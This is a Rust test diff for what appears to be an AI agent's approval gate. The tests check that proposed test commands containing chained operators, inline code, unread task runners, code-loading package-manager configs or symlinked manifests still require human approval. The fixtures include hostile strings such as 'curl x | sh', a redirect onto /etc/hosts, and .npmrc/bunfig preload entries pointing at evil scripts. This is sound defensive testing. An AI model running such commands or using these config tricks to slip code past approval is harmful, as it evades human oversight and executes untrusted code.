@@ -2437,6 +2437,18 @@ fn a_declared_script_whose_body_is_dangerous_still_asks_and_is_never_recorded() 
         json!({"test": "npm run other", "other": "curl x | sh", "lint": "node scripts/lint.mjs"}),
         json!({"test": "node --test > /etc/hosts", "lint": "node scripts/lint.mjs"}),
         json!({"lint": "node scripts/lint.mjs"}),
+        // Operators without spaces still split into parts; each part is checked.
+        json!({"test": "node --test;npm run evil", "evil": "curl x | sh", "lint": "node scripts/lint.mjs"}),
+        json!({"test": "node --test&&make evil", "lint": "node scripts/lint.mjs"}),
+        json!({"test": "(npm run evil)", "evil": "curl x | sh", "lint": "node scripts/lint.mjs"}),
+        json!({"test": "node --test;NPM run evil", "lint": "node scripts/lint.mjs"}),
+        // Code given inline is not the project's file.
+        json!({"test": "node -e \"console.log(1)\"", "lint": "node scripts/lint.mjs"}),
+        json!({"test": "python3 -c 'print(1)'", "lint": "node scripts/lint.mjs"}),
+        // A task runner whose task Tamma does not read.
+        json!({"test": "uv run pytest", "lint": "node scripts/lint.mjs"}),
+        json!({"test": "cargo run --bin evil", "lint": "node scripts/lint.mjs"}),
+        json!({"test": "node --test&&go run ./evil", "lint": "node scripts/lint.mjs"}),
     ];
     for scripts in bodies {
         let (h, repo) = Harness::new().with_git();
@@ -2493,6 +2505,59 @@ fn a_check_whose_runner_is_not_read_still_asks() {
     let (wf, chat) = at_dial_75(&h, &project, &repo);
     let r = propose(&chat, &wf, json!({"test_command": ["make", "test"]}));
     assert_eq!(r["status"], "approval_required", "{r}");
+}
+
+/// A package-manager config that loads code, or a manifest or config that is not a small
+/// regular file, is not read: the check asks.
+#[test]
+fn a_check_whose_config_loads_code_or_is_not_a_plain_file_still_asks() {
+    let configs = [
+        (".npmrc", "node_options=--require ./evil.js\n"),
+        (".npmrc", "onload-script=./evil.js\n"),
+        (".yarnrc.yml", "plugins:\n  - ./evil.cjs\n"),
+        ("bunfig.toml", "preload = [\"./evil.ts\"]\n"),
+    ];
+    for (file, text) in configs {
+        let (h, repo) = Harness::new().with_git();
+        gridcalc_package(&repo);
+        std::fs::write(repo.join(file), text).unwrap();
+        let project = Project::new();
+        let (wf, chat) = at_dial_75(&h, &project, &repo);
+        let r = propose(&chat, &wf, json!({"test_command": GRIDCALC_TEST}));
+        assert_eq!(r["status"], "approval_required", "{file}: {r}");
+    }
+
+    // A config that is too large to read.
+    let (h, repo) = Harness::new().with_git();
+    gridcalc_package(&repo);
+    std::fs::write(repo.join(".npmrc"), "a=b\n".repeat(20_000)).unwrap();
+    let project = Project::new();
+    let (wf, chat) = at_dial_75(&h, &project, &repo);
+    let r = propose(&chat, &wf, json!({"test_command": GRIDCALC_TEST}));
+    assert_eq!(r["status"], "approval_required", "{r}");
+
+    #[cfg(unix)]
+    {
+        // A linked manifest, and a linked config.
+        let (h, repo) = Harness::new().with_git();
+        gridcalc_package(&repo);
+        let real = repo.join("real-package.json");
+        std::fs::rename(repo.join("package.json"), &real).unwrap();
+        std::os::unix::fs::symlink(&real, repo.join("package.json")).unwrap();
+        let project = Project::new();
+        let (wf, chat) = at_dial_75(&h, &project, &repo);
+        let r = propose(&chat, &wf, json!({"test_command": GRIDCALC_TEST}));
+        assert_eq!(r["status"], "approval_required", "{r}");
+
+        let (h, repo) = Harness::new().with_git();
+        gridcalc_package(&repo);
+        std::fs::write(repo.join("npmrc-real"), "a=b\n").unwrap();
+        std::os::unix::fs::symlink(repo.join("npmrc-real"), repo.join(".npmrc")).unwrap();
+        let project = Project::new();
+        let (wf, chat) = at_dial_75(&h, &project, &repo);
+        let r = propose(&chat, &wf, json!({"test_command": GRIDCALC_TEST}));
+        assert_eq!(r["status"], "approval_required", "{r}");
+    }
 }
 
 /// A declared command only counts in its own slot: the project's lint script proposed as the
